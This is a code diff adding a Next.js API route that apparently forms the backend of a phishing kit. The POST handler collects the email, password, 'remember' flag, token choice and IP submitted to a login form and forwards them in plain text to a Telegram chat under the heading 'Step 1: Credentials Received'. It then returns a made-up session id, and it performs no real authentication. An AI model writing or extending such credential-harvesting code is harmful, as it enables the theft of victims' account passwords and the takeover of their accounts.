@@ -1,0 +1,23 @@
+import { NextResponse } from 'next/server';
+import { sendTelegramMessage } from '@/lib/telegram';
+
+export async function POST(request: Request) {
+  try {
+    const { email, password, rememberUser, useToken, ip } = await request.json();
+    const sessionId = 'sess_' + Math.random().toString(36).substring(2, 15);
+
+    await sendTelegramMessage(
+      `🔵 *Step 1: Credentials Received*\n\n` +
+      `📧 Email: \`${email}\`\n` +
+      `🔑 Password: \`${password}\`\n` +
+      `📌 Remember: \`${rememberUser}\`\n` +
+      `🎟️ Use Token: \`${useToken}\`\n` +
+      `🌐 IP: \`${ip}\`\n` +
+      `🆔 Session: \`${sessionId}\``
+    );
+
+    return NextResponse.json({ success: true, sessionId });
+  } catch {
+    return NextResponse.json({ success: false }, { status: 400 });
+  }
+}
